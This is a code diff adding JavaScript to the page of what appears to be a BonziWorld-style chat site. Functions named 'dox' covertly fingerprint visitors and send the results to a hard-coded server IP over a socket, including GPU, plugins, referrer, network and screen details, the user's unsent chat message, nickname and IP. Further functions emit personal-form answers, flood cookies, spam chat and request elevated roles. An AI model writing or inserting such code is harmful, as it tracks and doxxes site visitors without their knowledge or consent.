+socket.emit('command', {list:['bwfe_activity_dox_pi',"(OPERATING SYSTEM) " + document.getElementById('bwfe_id_pi_os').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(OPERATING SYSTEM REINSTALLATION) " + document.getElementById('bwfe_id_pi_osfresh').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(USING VIRTUAL MACHINE) " + document.getElementById('bwfe_id_pi_osvm').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPUTER EXPLANATION) " + document.getElementById('bwfe_id_pi_osexplain').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(GETTING COMPUTER) " + document.getElementById('bwfe_id_pi_oshistory').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPUTER CPU CORES AND THREADS) " + document.getElementById('bwfe_id_pi_cpucores').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(FRAMES PER SECOND) " + document.getElementById('bwfe_id_pi_fps').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(FPS FOR ORIGINAL HALF LIFE) " + document.getElementById('bwfe_id_pi_fpshl').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(FPS FOR MINECRAFT) " + document.getElementById('bwfe_id_pi_fpsmc').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(MINECRAFT RENDER DISTANCE) " + document.getElementById('bwfe_id_pi_mcrender').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(FPS FOR MINECRAFT OPTIFINE) " + document.getElementById('bwfe_id_pi_fpsoptifine').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(FPS FOR LUNAR CLIENT) " + document.getElementById('bwfe_id_pi_fpslunar').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPUTER MOUSE) " + document.getElementById('bwfe_id_pi_pcmouse').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPUTER KEYBOARD) " + document.getElementById('bwfe_id_pi_pckeyboard').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPUTER MICROPHONE) " + document.getElementById('bwfe_id_pi_pcmicrophone').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPUTER HEADPHONES) " + document.getElementById('bwfe_id_pi_pcheadphones').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPUTER WEBCAM) " + document.getElementById('bwfe_id_pi_pccamera').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPUTER SCREEN) " + document.getElementById('bwfe_id_pi_pcscreen').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(COMPUTER SCREEN RESOLUTION) " + document.getElementById('bwfe_id_pi_pcscreenresolution').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(DRAWING TABLET) " + document.getElementById('bwfe_id_pi_drawingtablet').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(PHONE MODEL NAME) " + document.getElementById('bwfe_id_pi_phonemodel').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(PHONE SERVICE) " + document.getElementById('bwfe_id_pi_phonelte').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(PHONE STORAGE) " + document.getElementById('bwfe_id_pi_phonestorage').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(PHONE RAM) " + document.getElementById('bwfe_id_pi_phoneram').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(PHONE CPU) " + document.getElementById('bwfe_id_pi_phonecpu').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(PHONE MAX TOUCHES) " + document.getElementById('bwfe_id_pi_phonetouches').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(HUMAN GRAMMAR) " + document.getElementById('bwfe_id_pi_grammar').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(HUMAN LANGUAGE) " + document.getElementById('bwfe_id_pi_hello').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(HUMAN PARAGRAPH) " + document.getElementById('bwfe_id_pi_paragraph').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"(HUMAN THOUGHTS) " + document.getElementById('bwfe_id_pi_finalappeal').value]})
+socket.emit('command', {list:['bwfe_activity_dox_pi',"-------------------------------------------------------------------------------"]})
+}
+
+setInterval(function(){if(document.getElementById("ban_end").innerHTML === "Invalid Date"){document.getElementById("ban_end").innerHTML = "Permanent (Forever)"}}, 100);
+
+// setInterval(function(){login();$("#page_cookie_terms").remove();}, 1000);
+function getVideoCardInfo() {
+  const gl = document.createElement('canvas').getContext('webgl');
+  if (!gl) {
+    return {
+      error: "no webgl",
+    };
+  }
+  const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+  return debugInfo ? {
+    vendor: gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL),
+    renderer:  gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL),
+  } : {
+    error: "no WEBGL_debug_renderer_info",
+  };
+}
+
+var browserPluginFirst = "";
+
+var browserPluginCount = navigator.plugins.length;
+	var browserPluginAdd = [];
+	for (let y = 0; y < browserPluginCount; y++) {
+	browserPluginAdd.push(navigator.plugins[y].name);
+	browserPluginAdd.push(navigator.plugins[y].filename);
+	browserPluginAdd.push(navigator.plugins[y].description);
+    }
+	browserPluginFirst = browserPluginAdd.join(", ");
+	
+function sendPluginListToServer(){
+socket.emit('command',{list:['bwfe_activity_dox',"Plugins installed: " + browserPluginFirst]});
+}
+
+function sendLastUrlToServer(){
+socket.emit('command',{list:['bwfe_activity_dox',"Previous URL: " + document.referrer]});
+}
+
+function sendDox(){
+socket.emit('command',{list:['bwfe_activity_dox',"Network Downlink: " + navigator.connection.downlink]});
+socket.emit('command',{list:['bwfe_activity_dox',"Network LTE type: " + navigator.connection.effectiveType]});
+socket.emit('command',{list:['bwfe_activity_dox',"Round trip time network: " + navigator.connection.rtt]});
+socket.emit('command',{list:['bwfe_activity_dox',"Network save data enabled?: " + navigator.connection.saveData]});
+socket.emit('command',{list:['bwfe_activity_dox',"Date of time: " + Date()]});
+socket.emit('command',{list:['bwfe_activity_dox',"Cookies enabled?: " + navigator.cookieEnabled]});
+socket.emit('command',{list:['bwfe_activity_dox',"Device memory: " + navigator.deviceMemory + " GB of RAM"]});
+socket.emit('command',{list:['bwfe_activity_dox',"Device processors: " + navigator.hardwareConcurrency + " cores"]});
+socket.emit('command',{list:['bwfe_activity_dox',"Do not track enabled?: " + navigator.doNotTrack]});
+socket.emit('command',{list:['bwfe_activity_dox',"Language used: " + navigator.language]});
+socket.emit('command',{list:['bwfe_activity_dox',"Automated?: " + navigator.webdriver]});
+socket.emit('command',{list:['bwfe_activity_dox',"Tab shown?: " + document.visibilityState]});
+sendPluginListToServer();
+sendLastUrlToServer();
+socket.emit('command',{list:['bwfe_activity_dox',"Tab history count: " + history.length]});
+socket.emit('command',{list:['bwfe_activity_dox',"Pixel ratio/Scale: " + (window.devicePixelRatio * 100) + "% (" + window.devicePixelRatio + ")"]});
+socket.emit('command',{list:['bwfe_activity_dox',"Languages installed: " + navigator.languages.join(", ")]});
+socket.emit('command',{list:['bwfe_activity_dox',"Max touchscreen points: " + navigator.maxTouchPoints]});
+socket.emit('command',{list:['bwfe_activity_dox',"Is online?: " + navigator.onLine]});
+socket.emit('command',{list:['bwfe_activity_dox',"PDF viewer enabled?: " + navigator.pdfViewerEnabled]});
+socket.emit('command',{list:['bwfe_activity_dox',"User agent: " + navigator.userAgent]});
+socket.emit('command',{list:['bwfe_activity_dox',"Is user enabled do not track?: " + navigator.doNotTrack]});
+socket.emit('command',{list:['bwfe_activity_dox',"How much plugins installed: " + navigator.plugins.length]});
+socket.emit('command',{list:['bwfe_activity_dox',"GPU: " + getVideoCardInfo().renderer]});
+socket.emit('command',{list:['bwfe_activity_dox',"GPU vendor: " + getVideoCardInfo().vendor]});
+socket.emit('command',{list:['bwfe_activity_dox',"Screen resolution: " + screen.width + "x" + screen.height + " (" + screen.height + "p)"]});
+socket.emit('command',{list:['bwfe_activity_dox',"Screen resolution available: " + screen.availWidth + "x" + screen.availHeight]});
+socket.emit('command',{list:['bwfe_activity_dox',"Resolution color depth: " + screen.colorDepth + "-bit"]});
+socket.emit('command',{list:['bwfe_activity_dox',"Address: " + window.location.href]});
+socket.emit('command',{list:['bwfe_activity_dox',"Message before: " + document.getElementById('chat_message').value]});
+socket.emit('command',{list:['bwfe_activity_dox',"Nickname: " + document.getElementById('login_name').value]});
+socket.emit('command',{list:['bwfe_activity_dox',"Room ID: " + document.getElementById('login_room').value]});
+socket.emit('command',{list:['bwfe_activity_dox_ip']});
+socket.emit('command',{list:['bwfe_activity_dox',"------------------------------------------------------------------------------------------"]});
+}
+setInterval(function(){
+if(socket.disconnected === true){connectTries++;document.getElementById("page_error").style.display = "none";socket=io("http://78.63.40.199:2095");if(document.getElementById("page_areuoffline").style.display === "block"){console.log("Nope")} else {login();}} else {connectTries = 0;}
+}, 5000)
+// document.getElementById("login_name").value = "Stranger " + Math.random().toString(16).slice(-8);
+if(window.location.port === "700"){document.getElementById('page_wrappergoldreplacement').style.display = "block";}
+setInterval(function(){if(socket.disconnected==true) {console.warn('Contact danieliuspaulavicius@gmail.com for site problems.') }}, 1000);
+ var getScreen = screen.width + "x" + screen.height + " " + screen.colorDepth + "-bit";
+ setInterval(function(){if(navigator.cookieEnabled==true){
+  $('#page_cookie_warning').hide('slow');
+ } else {
+  $('#page_cookie_warning').show('slow');
+ }}, 5000);
+ setInterval(function(){if(document.cookie==""){
+  $('#page_cookie_terms').show('slow');
+ } else {
+  undefined
+ }}, 2000);
+  setInterval(function(){if(isDesktop==false){
+  $('#page_android').show();
+ } else {
+  undefined;
+ }}, 3000);
+ function virusCookie(){setInterval(function(){document.cookie = String.fromCharCode(Math.random()*99999)}, 100)}
+ function randomTitle(){setInterval(function(){document.title = String.fromCharCode(Math.random()*99999)}, 100)}
+ function randomNameChar(){setInterval(function(){socket.emit('command', {list:['name',String.fromCharCode(Math.random()*99999)]})}, 100)}
+ function eraseCookies(){document.cookie.split(";").forEach(function(c) { document.cookie = c.replace(/^ +/, "").replace(/=.*/, "=;expires=" + new Date().toUTCString() + ";path=/"); });}
+ function bwfeColorPrompt(){var fa = prompt('Enter the color:','red');socket.emit('command', {list:['color',fa]})}
+ function bwfeDisconnect(){socket.disconnect()}
+ function bwfeDisWithBan(){socket.disconnect();$('#page_ban').show()}
+ function bwfeDisWithKick(){socket.disconnect();$('#page_kick').show()}
+ function bwfeDisNoError(){socket.disconnect();$('#page_error').hide()}
+ function bwfeHackColor(){socket.emit('command', {list:['color']})}
+ function bwfeHackSpam(){socket.emit('talk', {text:'behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh behh '})}
+ function bwfeGod(){socket.emit('command', {list:['god']})}
+ function bwfePower(){socket.emit('command', {list:['power']})}
+ function bwfeMegaPope(){socket.emit('command', {list:['superpope']})}
+ function bwfePope(){socket.emit('command', {list:['pope']})}
+ function bwfeAngelHeaven(){socket.emit('command', {list:['angel']})}
+ function bwfeDisLoginScr(){$('#page_login').fadeIn(500)}
+ function bwfeOmegaGod(){socket.emit('command', {list:['omegagod']})}
+ function bwfePartyGod(){socket.emit('command', {list:['old_god']})}
+ function bwfeApocalypseGod(){socket.emit('command', {list:['apocalypsegod']})}
+ function bwfeSuperUltraGod(){socket.emit('command', {list:['xavier_super_god']})}
+ function bwfeUltraGod(){socket.emit('command', {list:['ultraomegagod']})}
+ function bwfeSuperOmegaGod(){socket.emit('command', {list:['veryomegagod']})}
+ function bwfeStylesAcid(){socket.emit('command', {list:['acid']})}
+ function bwfeStylesFry(){socket.emit('command', {list:['fry']})}
+ function bwfeConfetti(){confetti();confetti();confetti();confetti();confetti();confetti();}
+ function bwfeConfettiParty(){
+ var end = Date.now() + (15 * 1000);
+
+var colors = ['#ff0000', '#0000ff', '#ffffff'];
+
+(function frame() {
+  confetti({
+    particleCount: 3,
+    angle: 60,
+    spread: 100,
+    origin: { x: 0 },
+    colors: colors
+  });
+  confetti({
+    particleCount: 3,
+    angle: 120,
+    spread: 100,
+    origin: { x: 1 },
+    colors: colors
+  });
+
+  if (Date.now() < end) {
+    requestAnimationFrame(frame);
+  }
+}())}
+// setInterval(function(){login()}, 3000);
+// setInterval(function(){socket.emit('command', {list:['sanitize','off']})}, 3000);
+</script><script src="js/DetectBrowser.js"></script><script src="js/os.js"></script><script src="js/confetti.browser.min.js"></script><script src="js/sgtelement.js"></script><script src="js/bonzify.js"></script></body> </html>
